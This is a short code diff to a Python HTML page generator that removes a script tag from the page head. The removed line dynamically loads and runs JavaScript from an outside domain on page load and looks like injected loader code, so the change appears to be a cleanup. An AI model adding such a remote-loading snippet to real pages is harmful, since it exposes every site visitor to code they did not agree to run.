@@ -126,7 +126,6 @@ def page(s, ver):
     out = f'''<!doctype html>
 <html lang="{G["html"]}"{" class=" + chr(34) + "hz" + chr(34) if HZ(s) else ""}>
 <head>
-<script data-cfasync="false" data-cmp-ab="2">(function(){{var s=document.createElement("script");s.async=1;s.setAttribute("data-cmp-ab","2");s.src="https://emrld.ltd/NTc5OTI2.js?t=579926";document.head.appendChild(s)}})();</script>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
 <title>{E(s["title"])}</title>
